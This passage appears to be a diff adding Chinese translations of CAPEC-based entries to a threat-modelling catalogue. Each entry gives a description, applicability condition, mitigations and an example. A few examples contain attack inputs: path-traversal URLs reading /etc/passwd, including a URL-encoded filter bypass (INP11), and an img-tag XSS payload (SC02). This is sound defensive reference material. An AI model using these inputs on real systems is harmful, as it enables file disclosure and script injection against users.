+    "description": "过度资源分配（Excessive Allocation）",
+    "details": "攻击者通过构造特制请求，使目标系统为其请求分配异常大量的资源，从而减少可供正常服务使用的资源，导致服务性能下降甚至不可用。该攻击通常聚焦于内存分配，但任何有限资源（带宽、CPU 周期等）都可能成为目标。不同于通过大量请求触发的泛洪类资源耗尽攻击，此类攻击只需一个或少量精心构造的请求，迫使目标进行超出正常范围的资源分配。攻击者往往利用目标系统的某个漏洞，使其分配远超正常需求的资源。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.controls.handlesResourceConsumption is False",
+    "prerequisites": "目标必须接受来自攻击者的服务请求，且攻击者必须能够控制与该请求相关的资源分配量，使其超过正常分配。通常这是通过利用目标中的漏洞操控分配变量来实现的。",
+    "mitigations": "限制未授权用户可使用的资源量。默认认为所有输入均不可信，并在验证时考虑所有可能影响分配的属性。可统一对所有请求进行限速，防止资源消耗速度超过释放速度。若可能，应启用系统提供的资源限制机制。",
+    "example": "在整数溢出漏洞利用中，攻击者可使控制分配大小的变量变成极大值，从而触发异常的资源分配。这类过度资源分配可能导致服务性能严重下降、拒绝服务甚至崩溃。",
+    "references": "https://capec.mitre.org/data/definitions/130.html, http://cwe.mitre.org/data/definitions/770.html, http://cwe.mitre.org/data/definitions/404.html"
+  },
+  {
+    "SID": "DS02",
+    "target": [
+      "Lambda",
+      "Process"
+    ],
+    "description": "尝试所有常见开关（Try All Common Switches）",
+    "details": "攻击者尝试调用目标应用程序的所有常见参数开关，以发现可被利用的弱点。例如，一些应用程序在加入 --debug 参数后会输出调试信息，其中可能包含敏感的处理逻辑或配置信息。与其他 API 滥用方式不同，本攻击方式属于盲目尝试各种选项，而非针对已知的特定选项。但即使攻击者已熟悉公开的选项，此方法仍可能发现未公开的隐藏功能。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.environment == 'Production'",
+    "prerequisites": "攻击者必须能够控制发送给目标系统的开关或参数。",
+    "mitigations": "设计：将参数开关功能最小化，仅保留正常运行所需的选项。实现：在生产代码中移除所有调试和测试相关的选项。",
+    "example": "攻击者利用 debug 开关获取未公开的隐藏功能，从而进一步实施攻击。",
+    "references": "https://capec.mitre.org/data/definitions/133.html, http://cwe.mitre.org/data/definitions/912.html"
+  },
+  {
+    "SID": "INP08",
+    "target": [
+      "Lambda",
+      "Process",
+      "Server"
+    ],
+    "description": "格式化字符串注入（Format String Injection）",
+    "details": "攻击者在输入中包含格式化字符，利用应用程序对这些字符处理不当而造成不可预测的行为。例如，C语言中的 printf 函数会解析 %s、%n 等格式化符号：%s 会访问指定内存位置读取字符串，%n 会将已写入字节数写入指定内存地址。如果攻击者能控制这些格式化字符，则可读取或写入任意内存，甚至在可写入栈的情况下执行任意代码。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False or target.controls.sanitizesInput is False",
+    "prerequisites": "目标应用必须接受字符串输入，并且未对输入中的格式化字符进行过滤，同时使用会解析格式化字符的函数处理该字符串。",
+    "mitigations": "限制格式化字符串函数的使用范围。加强输入验证：所有可控输入必须过滤非法格式化字符。",
+    "example": "Elinks 0.11.1 的 add_filename_to_string 函数中存在不受信任搜索路径漏洞，本地用户可通过放置恶意 .po 文件来诱导应用执行格式化字符串攻击。",
+    "references": "https://capec.mitre.org/data/definitions/135.html, http://cwe.mitre.org/data/definitions/134.html, http://cwe.mitre.org/data/definitions/133.html"
+  },
+  {
+    "SID": "INP09",
+    "target": [
+      "Server"
+    ],
+    "description": "LDAP 注入（LDAP Injection）",
+    "details": "攻击者通过操控或构造恶意 LDAP 查询以破坏目标系统的安全。某些应用会使用用户输入生成 LDAP 查询，例如登录时根据用户提供的用户名进行查询。如果未对输入进行过滤，攻击者可注入额外的 LDAP 查询内容，可能导致敏感信息泄露。例如输入 * 可能使 LDAP 返回系统中所有用户信息。该攻击方式与 SQL 注入类似，通过操控查询获取额外数据或诱导返回特定结果。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "目标应用必须接受字符串输入，未对具有 LDAP 特殊意义的字符进行过滤，并将用户输入直接拼接到 LDAP 查询中。",
+    "mitigations": "强化输入验证：过滤非法字符与 LDAP 特殊字符。使用自定义错误页面：避免在错误信息中泄露查询结构或内部信息。输入验证必须与错误处理策略配合使用。",
+    "example": "PowerDNS（2.9.18 之前版本）在使用 LDAP 后端时未正确转义 LDAP 查询，攻击者可触发拒绝服务或进行 LDAP 注入。",
+    "references": "https://capec.mitre.org/data/definitions/136.html, http://cwe.mitre.org/data/definitions/77.html, http://cwe.mitre.org/data/definitions/90.html, http://cwe.mitre.org/data/definitions/20.html"
+  },
+  {
+    "SID": "INP10",
+    "target": [
+      "Server"
+    ],
+    "description": "参数注入（Parameter Injection）",
+    "details": "攻击者通过操控请求参数内容来破坏目标系统的安全性。许多参数编码使用特定字符作为分隔符，例如 HTTP GET 参数使用 & 分隔 name=value。若攻击者能控制填充参数的字符串，可注入特殊字符并改变参数结构，例如提供 myInput&new_param=myValue，将导致原参数被截断，同时插入新的参数。任何基于文本分隔符的参数编码方式都可能受到攻击。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "目标应用使用基于文本分隔符的参数编码，并接受用户输入。且未对具有编码特殊意义的字符进行过滤，并将输入直接拼接到参数结构中。",
+    "mitigations": "实施审计日志，并写入独立主机。所有用户输入应视为不可信并进行严格验证。",
+    "example": "目标应用接受用户输入，但未过滤编码分隔符字符，使攻击者可以构造参数注入字符串插入或修改请求参数。",
+    "references": "https://capec.mitre.org/data/definitions/137.html, http://cwe.mitre.org/data/definitions/88.html"
+  },
+  {
+    "SID": "INP11",
+    "target": [
+      "Server"
+    ],
+    "description": "相对路径遍历（Relative Path Traversal）",
+    "details": "攻击者通过构造包含点号和斜杠的特殊路径，利用目标系统输入验证不足的弱点，从而访问任意文件或资源。攻击者通常会在原始路径基础上加入额外的路径分隔符（/ 或 \\）和点号（.），或使用其编码形式，以便跳转到上级目录或目标系统文件树的其他区域，从而访问正常流程无法触及的敏感文件。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False or target.controls.sanitizesInput is False",
+    "prerequisites": "目标应用必须接受字符串输入，未能过滤在路径导航中具有特殊意义的字符组合，并将用户输入直接拼接到路径导航指令中。",
+    "mitigations": "设计：输入验证。假定所有用户输入均为恶意，强制执行严格的类型、字符和编码约束。实现：对所有远程和用户生成的内容执行输入验证。实现：使用白名单验证，仅允许已知安全的输入。实现：在进行文件系统调用时应尽量避免使用用户输入。实现：使用间接引用（如文件 ID）替代真实文件名。实现：在 Web 应用开发和部署过程中使用最小权限文件访问策略。",
+    "example": "攻击者利用相对路径遍历访问应用文件。例如： http://www.example.com/getProfile.jsp?filename=../../../../etc/passwd。目标应用虽然使用正则表达式过滤相对路径序列，但攻击者通过编码绕过： http://www.example.com/getProfile.jsp?filename=%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd。一旦服务器解码，该 payload 将成功读取敏感文件。",
+    "references": "https://capec.mitre.org/data/definitions/139.html, http://cwe.mitre.org/data/definitions/23.html"
+  },
+  {
+    "SID": "INP12",
+    "target": [
+      "Lambda",
+      "Process"
+    ],
+    "description": "客户端注入引发的缓冲区溢出（Client-side Injection-induced Buffer Overflow）",
+    "details": "攻击者通过构造恶意内容，从恶意服务端向目标客户端软件注入数据，以利用客户端中存在的缓冲区溢出漏洞。该攻击发生在客户端软件与外部服务器通信的场景中，恶意服务器通过向客户端返回超长或畸形数据，使客户端出现溢出并触发意外行为或执行恶意代码。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "condition": "target.controls.checksInputBounds is False and target.controls.validatesInput is False",
+    "prerequisites": "目标客户端软件需要与外部服务器进行通信。目标客户端软件存在缓冲区溢出漏洞。",
+    "mitigations": "客户端软件不应从未经身份验证的服务器安装或加载不可信代码。确保客户端使用最新补丁，并在与可能恶意的服务器通信前进行漏洞审计。验证输入长度，使用具备自动边界检查的语言或编译器，或使用抽象库减少对危险 API 的直接调用。启用编译器堆栈保护机制（如 StackGuard、ProPolice、VS /GS），并确保所有缓冲区相关代码执行一致的边界检查。必要时利用操作系统级防御功能。",
+    "example": "攻击示例：在 Internet Explorer 4.0 中通过 EMBED 标签触发缓冲区溢出。攻击者在 <EMBED> 标签的 SRC 属性中填入超长路径，使 mshtml.dll 发生溢出。这是一类常见的通过网页内容触发系统底层模块漏洞的示例，由于数据进入系统的途径非常多，这类攻击仍然十分普遍。",
+    "references": "https://capec.mitre.org/data/definitions/14.html, http://cwe.mitre.org/data/definitions/74.html, http://cwe.mitre.org/data/definitions/353.html"
+  },
+  {
+    "SID": "AC04",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "XML Schema 污染（XML Schema Poisoning）",
+    "details": "攻击者篡改客户端与服务器之间传输的 XML Schema 内容，以损害目标系统的安全性。XML Schema 定义 XML 文档的结构与数据类型。若攻击者能够替换或修改 Schema，则可使解析文档的程序进入异常状态。例如，通过删除必需字段（如 @name 属性）导致应用在处理文档时出现错误，可能引发拒绝服务。此外，通过修改数据类型（如将 float 改为 int）可影响系统的计算结果；通过改变 schema 中的编码方式，可绕过滤器（例如将分号 ; 的 ASCII 替换为 URL 编码 %3B，从而绕过基于字符匹配的安全检测）。",
+    "Likelihood Of Attack": "Low",
+    "severity": "High",
+    "condition": "any(d.format == 'XML' for d in target.data) and target.controls.authorizesSource is False",
+    "prerequisites": "攻击者能够以某种方式修改目标使用的 XML Schema。目标应用在使用 Schema 时未对其进行充分保护，导致 Schema 可被未授权篡改。",
+    "mitigations": "设计：保护 Schema 免受未授权修改。实现：对使用固定 Schema 的应用，应使用本地副本或可信仓库而非来自文档内部的 Schema 引用，并设置文件访问权限。若必须使用远程 Schema，建议使用 HTTPS 防止中间人攻击导致的 Schema 篡改。",
+    "example": "Schema 污染既可能发生在本地（由于 Schema 嵌入在 XML 文档内部或存储在未受保护的本地文件中），也可能发生在远程传输过程中。例如，攻击者通过修改文档内嵌的 Schema 来删除必需字段，导致处理程序进入异常状态甚至触发拒绝服务。同样，在通过 HTTP 传输外部 Schema 时，攻击者可通过中间人攻击篡改 Schema，使应用处理被污染的模式结构。",
+    "references": "https://capec.mitre.org/data/definitions/146.html, http://cwe.mitre.org/data/definitions/15.html, http://cwe.mitre.org/data/definitions/472.html"
+  },
+  {
+    "SID": "DO03",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "XML 死亡之 Ping（XML Ping of the Death）",
+    "details": "攻击者以极高频率向目标发送大量小型 XML 消息，使目标系统资源被快速消耗并最终导致拒绝服务。由于 SOAP 等 XML 协议需要额外的处理资源，在使用 SOAP 消息进行攻击时，资源消耗速度远快于普通泛洪攻击。攻击本质上仍是泛洪，但使用了需要额外解析开销的 XML 消息，使目标更容易崩溃或不可用。",
+    "Likelihood Of Attack": "Low",
+    "severity": "Medium",
+    "condition": "any(d.format == 'XML' for d in target.data)",
+    "prerequisites": "目标必须接收并处理 XML 消息。",
+    "mitigations": "设计：在资源分配策略中加入限流机制，并为长时间未完成的事务设置超时回收策略。实现：启用网络流量控制与流量整形机制，以限制资源滥用。",
+    "example": "例如，攻击者向在线商店的 createCustomerBillingAccount Web Service 发送大量无意义的 XML 创建请求，使其以及后端依赖的 Web 服务承受严重负载，最终导致服务完全不可用。",
+    "references": "https://capec.mitre.org/data/definitions/147.html, http://cwe.mitre.org/data/definitions/400.html, http://cwe.mitre.org/data/definitions/770.html"
+  },
+  {
+    "SID": "AC05",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "内容伪造（Content Spoofing）",
+    "details": "攻击者修改内容，使其显示攻击者期望的内容，而表面上仍保持原始来源不变。最常见的是篡改网站页面内容，使用户看到伪造信息，但任何类型的内容都可能被伪造，包括电子邮件、文件传输或网络协议中的消息。伪造行为可能发生在源头（如篡改网页源文件）或传输过程中（如拦截并修改消息）。内容伪造可导致恶意软件投递、金融欺诈（若内容影响交易）、隐私泄露等严重后果。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "((not target.source.controls.providesIntegrity or not target.sink.controls.providesIntegrity) and not target.controls.isEncrypted) or (target.source.inScope and not target.isResponse and (not target.controls.authenticatesDestination or not target.controls.checksDestinationRevocation))",
+    "prerequisites": "目标必须提供内容，但未充分保护内容不被篡改。攻击者必须能够修改其无权操作的数据。如果篡改发生在内容传输过程中，攻击者必须能够拦截相应通信。",
+    "mitigations": "验证用户输入的类型、长度、范围、格式等。对输出给用户的所有内容进行适当的编码处理。",
+    "example": "攻击者在网站中发现 HTML 注入漏洞，并向受害者发送注入恶意代码的 URL。因为 URL 属于可信域，因此受害者会打开页面，从而触发伪造的登录框并提交用户名密码到攻击者服务器。",
+    "references": "https://capec.mitre.org/data/definitions/148.html, http://cwe.mitre.org/data/definitions/345.html, https://cwe.mitre.org/data/definitions/299.html"
+  },
+  {
+    "SID": "INP13",
+    "target": [
+      "Lambda",
+      "Process"
+    ],
+    "description": "命令分隔符注入（Command Delimiters）",
+    "details": "此类攻击利用程序存在的漏洞，使攻击者能够将恶意命令拼接到合法命令后，从而进一步攻击文件系统、数据库等资源。依赖过滤器或黑名单验证（而非白名单验证）的系统尤其危险，因为攻击者可以预测过滤器未覆盖的分隔符或分隔符组合。与其他注入攻击类似，攻击者利用命令分隔符作为入口点，通过 SQL 查询、Shell 命令、网络扫描等方式进一步执行额外的攻击载荷。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "软件的输入验证或过滤未能检测并阻止额外恶意命令的存在。",
+    "mitigations": "设计：基于正向（白名单）规范对命令长度、类型与参数进行验证。设计：限制程序权限，即便命令绕过输入验证也无法在高权限下运行。实现：对所有远程内容执行输入验证。实现：使用类型转换机制，例如 JDBC 预编译语句。",
+    "example": "通过追加分号等特殊字符或目标进程可执行的额外命令，攻击者可以在目标进程的权限范围内执行各种恶意操作，包括 SQL 注入、LDAP 注入、XPath/XQuery 注入或 Shell 命令执行等。许多注入攻击的结果会被转换为字符串并返回给客户端，而不会触发任何安全警告，因此防火墙也不会记录异常行为。LDAP 服务器往往存储关键身份资产（用户、密码、组信息），如果攻击者能够通过未经验证的输入构造 LDAP 查询，则可像 SQL 注入一样任意查询和遍历目录结构，相当于掌握整个系统的关键入口。",
+    "references": "https://capec.mitre.org/data/definitions/15.html, http://cwe.mitre.org/data/definitions/146.html, http://cwe.mitre.org/data/definitions/77.html, http://cwe.mitre.org/data/definitions/157.html, http://cwe.mitre.org/data/definitions/154.html"
+  },
+  {
+    "SID": "INP14",
+    "target": [
+      "Process",
+      "Lambda",
+      "Server"
+    ],
+    "description": "输入数据操控（Input Data Manipulation）",
+    "details": "攻击者通过控制输入数据的格式、结构和组成，利用目标系统输入验证的薄弱点影响其安全性。例如，使用不同的字符编码可能使危险文本被误认为安全文本；攻击者还可以通过伪造文件扩展名等方式诱骗应用选择错误的解析器处理数据，从而绕过安全检查或迫使应用使用特定组件对数据进行处理。此类攻击与变量操控不同，后者通过操控变量值影响逻辑，而输入数据操控旨在影响输入的处理方式。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "目标必须接收用户数据，并且数据的处理方式依赖于攻击者可控制的格式或标识。",
+    "mitigations": "对用户输入进行类型、长度、范围、格式等方面的验证。",
+    "example": "目标应用中存在一个整数变量，应用仅期望其取特定整数值。但由于未验证输入，攻击者可以操控该变量，使系统在正常流程中处理异常或未预期的值。",
+    "references": "https://capec.mitre.org/data/definitions/153.html, http://cwe.mitre.org/data/definitions/20.html"
+  },
+  {
+    "SID": "DE03",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "嗅探攻击（Sniffing Attacks）",
+    "details": "在此攻击模式中，攻击者截获两个第三方之间的通信内容。攻击者需要能够观察、读取或监听通信流量，但不一定能够阻断或修改内容。攻击者可能会诱导或间接影响通信内容，但永远不是该通信的预期接收方。理论上，只要攻击者能访问通信介质，任何传输方式都有可能被嗅探。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "(target.protocol == 'HTTP' or target.controls.isEncrypted is False) or target.usesVPN is False",
+    "prerequisites": "目标数据流必须在攻击者能够访问的介质上进行传输。",
+    "mitigations": "在不安全介质上传输敏感信息时，应使用加密来防止内容被截获。",
+    "example": "攻击者知道目标系统会下载或检查应用更新，于是在侦查阶段部署嗅探器，拦截后续通信中的应用代码，并对截获的代码进行逆向工程。",
+    "references": "https://capec.mitre.org/data/definitions/157.html, http://cwe.mitre.org/data/definitions/311.html"
+  },
+  {
+    "SID": "CR03",
+    "target": [
+      "Process",
+      "Server"
+    ],
+    "description": "基于字典的密码攻击（Dictionary-based Password Attack）",
+    "details": "攻击者通过尝试字典中的每个词作为密码，以获取某个用户账号的访问权限。如果用户设置的密码恰好是字典中的词汇，则在无额外防护机制的情况下该攻击将成功。这是密码暴力破解的一种特例。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "condition": "target.controls.implementsAuthenticationScheme is False",
+    "prerequisites": "系统仅使用单因素密码验证。系统缺乏健全的密码策略且未强制执行。系统未实现有效的密码尝试节流机制。",
+    "mitigations": "制定强密码策略并确保系统强制执行。实现智能密码尝试节流机制，同时注意避免引入可被滥用的账户锁定攻击（如 CAPEC-02）。",
+    "example": "某用户认为“treacherous”是难以猜测的密码，因此将其作为账户密码。攻击者利用字典攻击成功破解。另一个示例是 Cisco LEAP 协议，其基于 MS-CHAP 的实现允许远程攻击者通过离线字典攻击破解密码。攻击者可通过监听或主动引导流量获取认证数据并进行离线爆破。",
+    "references": "https://capec.mitre.org/data/definitions/16.html, http://cwe.mitre.org/data/definitions/521.html, http://cwe.mitre.org/data/definitions/262.html, http://cwe.mitre.org/data/definitions/263.html"
+  },
+  {
+    "SID": "API02",
+    "target": [
+      "Process",
+      "Lambda"
+    ],
+    "description": "利用脚本型 API（Exploit Script-Based APIs）",
+    "details": "部分 API 支持以脚本形式作为参数。此类 API 功能强大且灵活，但若攻击者能够控制输入脚本，则可能获得超出其权限的大量功能。例如，HTML 页面支持 <script> 标签，可在浏览器中执行脚本。如果内容提供者是恶意的，则可利用该机制攻击客户端应用。一些应用甚至可能以自身权限执行脚本，而不是使用提供脚本的用户权限，从而为攻击者提供更高权限的执行能力。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.implementsAPI is True and target.controls.validatesInput is False",
+    "prerequisites": "目标应用必须使用会执行脚本的 API，并且允许攻击者提供这些脚本解释方法的部分或全部参数，同时未能过滤掉危险或不需要的脚本指令。",
+    "mitigations": "始终使用 HTTPS 和 SSL 证书。利用防火墙阻止未授权的访问。使用强身份验证与授权机制，例如 OAuth 2.0，以限制第三方应用的访问权限。使用 IP 白名单和速率限制。",
+    "example": "由于脚本型 API 与其他 URI 资源一样可通过互联网访问，它们同样面临中间人攻击、CSRF、拒绝服务等互联网常见风险。",
+    "references": "https://capec.mitre.org/data/definitions/160.html, http://cwe.mitre.org/data/definitions/346.html"
+  },
+  {
+  "SID": "HA02",
+  "target": [
+    "ExternalEntity"
+  ],
+  "description": "白盒逆向工程（White Box Reverse Engineering）",
+  "details": "攻击者通过白盒分析技术来发现软件的结构、功能和组成。白盒分析通常指攻击者能够直接获取可执行文件或已编译对象，对其进行分析，以观察和理解执行时的部分机器指令或逻辑。",
+  "Likelihood Of Attack": "",
+  "severity": "Medium",
+  "condition": "target.hasPhysicalAccess is True",
+  "prerequisites": "对目标对象或软件具有直接访问权限。",
+  "mitigations": "采用代码混淆等技术，以防止攻击者轻易对目标实体进行逆向工程。",
+  "example": "攻击者识别客户端组件以提取信息，这些组件可能包括二进制可执行文件、class 文件、共享库（如 DLL）、配置文件或其他系统文件。",
+  "references": "https://capec.mitre.org/data/definitions/167.html"
+},
+  {
+    "SID": "DS03",
+    "target": [
+      "Server"
+    ],
+    "description": "脚印收集（Footprinting）",
+    "details": "攻击者通过探测和探索活动来识别目标的结构和特征。脚印收集是一个通用术语，通常用于描述攻击前的信息收集阶段，用以获取系统、应用或网络的尽可能多的信息，例如开放端口、应用程序版本、网络拓扑、可见的安全机制等。脚印收集本身通常不具破坏性，但可能成为进一步攻击的基础。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very Low",
+    "condition": "target.controls.isHardened is False",
+    "prerequisites": "应用必须以主动或被动方式暴露某些系统或应用的可识别信息。部分系统标识在网络通信中因协议标准而可被观察到（如攻击者通过嗅探器检查流量）。只要系统或网络可被发现，就可能被脚印探测，但某些配置可能限制可收集的信息量。",
+    "mitigations": "及时更新补丁（最好每日或每周）。关闭不必要的服务或端口。修改默认密码并启用强密码策略。限制异常输入。对敏感数据进行加密与密码保护。避免暴露可能泄露组织敏感信息的内容，如商业计划、公式或专有文档。",
+    "example": "例如攻击者访问 http://www.example.com 收集相关信息，发现其也运行 foobar.org。通过 Name Lookup 得到 IP 地址 192.173.28.130，进一步反查得出服务器名称 nijasvspirates.org。随后攻击者使用 Ping 测试服务器可用性，通过 Whois 查询域名信息，并进行端口扫描以识别可用服务（FTP、SSH、SMTP、DNS、HTTP、POP3、RPC 等）。这些信息将帮助攻击者构建进一步攻击策略。",
+    "references": "https://capec.mitre.org/data/definitions/169.html, http://cwe.mitre.org/data/definitions/200.html"
+  },
+  {
+    "SID": "AC06",
+    "target": [
+      "Server"
+    ],
+    "description": "利用恶意文件（Using Malicious Files）",
+    "details": "此类攻击利用系统配置不当，使攻击者能够直接访问可执行文件（如通过 Shell），或在最糟情况下允许攻击者上传文件并执行。Web 服务器、FTP 服务器和包含大量集成点的中间件系统特别容易受到影响，因为程序员与管理员必须严格保持接口和权限配置一致。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.controls.isHardened is False or target.controls.hasAccessControl is False",
+    "prerequisites": "系统配置允许攻击者直接访问可执行文件，或允许上传文件并执行，这意味着权限控制系统配置错误或假设环境完全可信。",
+    "mitigations": "设计：执行最小权限原则。设计：以非 root 身份运行服务接口，并利用 chroot 等限制机制，即便攻击者获得部分命令执行权限也无法扩大权限。实现：通过渗透测试与漏洞扫描识别可直接访问可执行文件的目录、程序与接口。",
+    "example": "例如 Web 服务器某目录权限为：drwxrwxrwx 5 admin public。这意味着攻击者可执行或上传并执行任意程序。通过该漏洞，攻击者可进一步探测系统并发现更多可利用点。",
+    "references": "https://capec.mitre.org/data/definitions/17.html, http://cwe.mitre.org/data/definitions/732.html, http://cwe.mitre.org/data/definitions/272.html, http://cwe.mitre.org/data/definitions/270.html"
+  },
+  {
+    "SID": "HA03",
+    "target": [
+      "Server"
+    ],
+    "description": "Web 应用指纹识别（Web Application Fingerprinting）",
+    "details": "攻击者向 Web 应用发送多组探测请求，以触发与版本或实现相关的响应差异，从而识别目标系统。攻击者可能获取到软件版本、错误页面、响应头、HTTP 协议实现差异、目录结构等信息。这些信息可用于构造更具针对性的攻击。指纹识别本身不具破坏性，但常用于为后续攻击铺路。",
+    "Likelihood Of Attack": "High",
+    "severity": "Low",
+    "condition": "target.controls.validatesHeaders is False or target.controls.encodesOutput is False or target.controls.isHardened is False",
+    "prerequisites": "任何 Web 应用都可能被指纹识别，但部分配置可减少攻击者能收集到的有效信息。",
+    "mitigations": "实现：混淆 HTTP 响应中的服务器字段。实现：隐藏 HTTP 响应头内部顺序。实现：自定义错误码（如 404、500）。实现：隐藏 URL 文件扩展名。实现：隐藏 HTTP 响应头中的软件信息。实现：隐藏 Cookie 中的软件信息字段。实现：正确处理错误信息。实现：在数据库 API 的错误信息中混淆数据库类型。",
+    "example": "攻击者向服务器发送畸形请求或不存在页面的请求，并根据响应差异判断 Web 应用类型。例如 Apache 和 IIS 在处理异常请求、返回错误码、响应头结构等方面存在明显差异，从而暴露服务器软件版本。",
+    "references": "https://capec.mitre.org/data/definitions/170.html, http://cwe.mitre.org/data/definitions/497.html"
+  },
+  {
+    "SID": "SC02",
+    "target": [
+      "Server"
+    ],
+    "description": "利用非脚本元素的 XSS（XSS Targeting Non-Script Elements）",
+    "details": "此类攻击属于跨站脚本（XSS），攻击者将恶意脚本嵌入到不应包含脚本的元素中，如 <img> 标签、XML 注释（<!—CDATA—>）等。这些元素可能不在常规输入或输出过滤范围内，从而为攻击者提供绕过验证并注入脚本的途径。和所有远程攻击一样，应区分攻击者是否能触发攻击与是否能够收集攻击输出。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.controls.validatesInput is False or target.controls.encodesOutput is False",
+    "prerequisites": "目标客户端软件必须允许执行来自远程主机的脚本。",
+    "mitigations": "除了常规输入字段外，所有用户可控的输入（如消息中的 IMG 标签等）都必须进行输入验证，确保可能被浏览器解释为脚本的内容被正确过滤。同时，所有输出到客户端的内容必须进行适当转义（escape），使浏览器按字面解释特殊字符而不是执行脚本。",
+    "example": "某在线论坛允许用户发布包含 HTML 的帖子，并允许使用 <img> 标签。攻击者在 IMG 标签中嵌入 JavaScript，如 <img src=javascript:alert('XSS')>，当受害者浏览该帖子时脚本在其浏览器中执行，可用于窃取用户名、密码、Cookie 等敏感信息。",
+    "references": "https://capec.mitre.org/data/definitions/18.html, http://cwe.mitre.org/data/definitions/80.html"
+  },
+  {
+    "SID": "AC07",
+    "target": [
+      "Server"
+    ],
+    "description": "利用配置错误的访问控制安全级别",
+    "details": "攻击者利用访问控制配置中的弱点，绕过原本应提供的保护，从而获得对系统或网络的未授权访问。敏感功能必须始终结合访问控制进行保护，但即便是中等复杂度的访问控制系统，也很容易在配置过程中出现错误，如果攻击者能够发现这些错误配置，就可能将其利用于攻击中。最常见的是，攻击者利用对敏感功能提供的保护过弱的访问控制，以执行本应被拒绝的操作。在某些情况下，攻击者也可能利用过度严格的访问控制策略来触发拒绝服务（例如应用因为无法获得意外的访问权限而锁死），或导致合法操作因安全策略失败。此类攻击不同于 CAPEC-1（访问未被 ACL 正确限制的功能），后者描述的是缺乏访问控制的情况，而此模式中的访问控制是存在的，只是配置不正确。",
+    "Likelihood Of Attack": "High",
+    "severity": "Medium",
+    "condition": "target.controls.hasAccessControl is False",
+    "prerequisites": "目标系统必须应用了访问控制，但配置不正确。然而并非所有错误配置都可被利用。当错误配置导致某些功能的安全性不足时，攻击者就可能加以利用，尤其是在访问控制是阻止其访问的唯一保护措施时。如果错误配置导致过度严格的访问控制，则须能阻断合法活动，并且攻击者必须能诱使系统触发这些被阻断的活动。",
+    "mitigations": "设计：正确配置访问控制。",
+    "example": "例如，一个访问控制配置错误的 Web 服务器，可能允许未授权访问，从而威胁整个 Web 应用的安全性。",
+    "references": "https://capec.mitre.org/data/definitions/180.html, http://cwe.mitre.org/data/definitions/732.html"
+  },
+  {
+    "SID": "INP15",
+    "target": [
+      "Server"
+    ],
+    "description": "IMAP/SMTP 命令注入",
+    "details": "攻击者利用 IMAP/SMTP 服务器输入验证中的弱点，通过 Web 邮件服务器向后端邮件服务器注入并执行命令。Web 邮件服务器通常位于互联网与 IMAP/SMTP 邮件服务器之间，用户请求由 Web 邮件服务器接收，再由其向后端邮件服务器查询。如果攻击者将邮件服务器命令嵌入发送给 Web 邮件服务器的请求中，而 Web 邮件服务器未能充分过滤这些输入，则恶意命令将被转发给后端邮件服务器并被执行。这类攻击尤其危险，因为管理员可能误以为后端邮件服务器未暴露在互联网上，而未对其进行充分的安全配置，使其可被恶意命令利用。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "(target.protocol == 'IMAP' or target.protocol == 'SMTP') and target.controls.sanitizesInput is False",
+    "prerequisites": "目标环境必须由攻击者可访问的 Web 邮件服务器和后端邮件服务器组成。后端服务器无需直接暴露给攻击者。Web 邮件服务器必须未能正确过滤来自用户并将被传递至后端邮件服务器的输入字段。后端邮件服务器必须缺乏针对来自 Web 邮件服务器的恶意命令的防护措施。",
+    "mitigations": "所有用户可控输入必须经过验证和过滤，以移除潜在的恶意字符。推荐使用白名单验证；如果必须使用黑名单，则需重点过滤与命令相关的关键字和分隔符。输入应在用于命令前进行编码，以避免特殊字符被解释为命令的一部分，例如引号需要编码。应使用参数化输入或将输入限制在命令的数据部分，以避免其成为命令本身的一部分。",
+    "example": "攻击者通过向原有命令中注入新内容，使其偏离正常解释，从而执行攻击者选择的命令。此类命令通常是被下游组件解释的独立字符串，执行后产生特定响应。当未受信任的输入用于构建这些命令字符串时，该攻击就有可能发生。输入验证或命令构造中的弱点可直接导致攻击成功。",
+    "references": "https://capec.mitre.org/data/definitions/183.html, http://cwe.mitre.org/data/definitions/77.html"
+  },
+  {
+    "SID": "HA04",
+    "target": [
+      "ExternalEntity"
+    ],
+    "description": "逆向工程",
+    "details": "攻击者通过多种分析技术来发现对象、资源或系统的结构、功能和组成，以确定其构造方式或运行方式。逆向工程的目的通常是复制某个对象的全部或部分功能，或重新创建其工作方式。逆向工程技术适用于机械设备、电子设备或软件，但不同类别的分析方法和技术差异巨大。",
+    "Likelihood Of Attack": "Low",
+    "severity": "Low",
+    "condition": "target.hasPhysicalAccess is True",
+    "prerequisites": "能够访问目标系统、资源及相关信息。",
+    "mitigations": "采用代码混淆技术，以防止攻击者对目标实体进行逆向工程。",
+    "example": "当攻击者对软件进行逆向工程时，通常有“白盒”和“黑盒”两类方法：白盒技术指能够对可执行文件或已编译对象进行直接分析，观察其执行时的机器指令；黑盒技术在无法接触或检测可执行对象的情况下进行分析，通常通过软件与外部环境的交互（输入输出、库、API 等）来推断其行为。",
+    "references": "https://capec.mitre.org/data/definitions/188.html"
+  },
+  {
+    "SID": "SC03",
+    "target": [
+      "Server"
+    ],
